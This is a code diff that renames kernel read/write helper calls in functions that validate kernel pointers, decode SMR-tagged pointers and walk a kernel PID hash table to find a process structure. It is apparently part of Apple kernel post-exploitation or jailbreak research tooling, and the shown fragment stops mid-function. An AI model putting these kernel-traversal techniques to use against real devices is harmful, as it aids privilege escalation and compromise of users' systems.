@@ -30,7 +30,7 @@ static BOOL RCRead(uint64_t address, void* output, size_t size) {
 }
 
 static BOOL RCKernelPointer(uint64_t value, uint32_t bits) {
-    uint64_t canonical = KRWCanonicalPointer(value, bits);
+    uint64_t canonical = krw_canonical_pointer(value, bits);
     if (bits == 39) {
         uint64_t top = canonical >> 32;
         return canonical != 0 && top >= UINT64_C(0xffffffc0) && top <= UINT64_C(0xfffffff0);
@@ -42,14 +42,14 @@ static BOOL RCKernelPointer(uint64_t value, uint32_t bits) {
 static BOOL RCReadPointer(uint64_t address, uint32_t bits, uint64_t* value) {
     uint64_t raw = 0;
     if (!RCRead(address, &raw, sizeof(raw))) return NO;
-    uint64_t resolved = KRWPointerForAccess(raw, bits);
+    uint64_t resolved = krw_access_pointer(raw, bits);
     if (!RCKernelPointer(resolved, bits)) return NO;
     *value = resolved;
     return YES;
 }
 
 uint64_t RCDemoPointerForAccess(uint64_t raw) {
-    return gLayoutReady ? KRWPointerForAccess(raw, gLayout.kernel_va_bits) : 0;
+    return gLayoutReady ? krw_access_pointer(raw, gLayout.kernel_va_bits) : 0;
 }
 
 BOOL RCDemoKernelPointer(uint64_t value) {
@@ -62,7 +62,7 @@ BOOL RCDemoReadPointer(uint64_t address, uint64_t* value) {
 
 static uint64_t RCDecodeSMRPointer(uint64_t raw, uint32_t bits) {
     if (bits == 39) {
-        uint64_t value = KRWCanonicalPointer(raw, bits);
+        uint64_t value = krw_canonical_pointer(raw, bits);
         const uint64_t smrBit = UINT64_C(2) << 37;
         const uint64_t compact = UINT64_C(0xffffffffffffc000) & ~smrBit;
         const uint64_t pointer = UINT64_C(0xffffffffffffffe0) & ~smrBit;
@@ -71,7 +71,7 @@ static uint64_t RCDecodeSMRPointer(uint64_t raw, uint32_t bits) {
         } else {
             value = (value & pointer) | smrBit;
         }
-        return KRWCanonicalPointer(value, bits);
+        return krw_canonical_pointer(value, bits);
     }
     const uint64_t mask = (UINT64_C(1) << 42) - 1;
     const uint64_t sign = UINT64_C(1) << 41;
@@ -82,7 +82,7 @@ static uint64_t RCDecodeSMRPointer(uint64_t raw, uint32_t bits) {
     } else {
         value &= ~UINT64_C(0x1f);
     }
-    uint64_t canonical = KRWCanonicalPointer(value, bits);
+    uint64_t canonical = krw_canonical_pointer(value, bits);
     const uint64_t tagMask = UINT64_C(0x0f00000000000000);
     return (canonical & ~tagMask) | (raw & tagMask);
 }
@@ -92,13 +92,13 @@ static BOOL RCResolveProc(const RCDemoLayout* layout, pid_t wanted, uint64_t* pr
     if (!layout || !proc || !RCRead(layout->pid_hash_descriptor, &descriptor, sizeof(descriptor))) return NO;
     unsigned shift = (unsigned)((descriptor >> 48) & 0x3f);
     uint64_t mask = shift < 64 ? UINT64_MAX >> shift : 0;
-    uint64_t table = KRWPointerForAccess(descriptor, layout->kernel_va_bits);
+    uint64_t table = krw_access_pointer(descriptor, layout->kernel_va_bits);
     if (shift < 32 || mask < 7 || mask > UINT16_MAX || (mask & (mask + 1)) || !RCKernelPointer(table, layout->kernel_va_bits)) return NO;
-    uint64_t index = KRWPIDHash((uint32_t)wanted) & mask;
+    uint64_t index = krw_pid_hash((uint32_t)wanted) & mask;
     uint64_t rawLink = 0;
     if (!RCRead(table + index * sizeof(uint64_t), &rawLink, sizeof(rawLink))) return NO;
     for (unsigned chain = 0; chain < 24 && rawLink; ++chain) {
-        uint64_t link = KRWPointerForAccess(rawLink, layout->kernel_va_bits);
+        uint64_t link = krw_access_pointer(rawLink, layout->kernel_va_bits);
         if (!RCKernelPointer(link, layout->kernel_va_bits) || link < RCProcPIDHashLinkOffset) break;
         uint64_t candidate = link - RCProcPIDHashLinkOffset;
         uint32_t pid = UINT32_MAX;
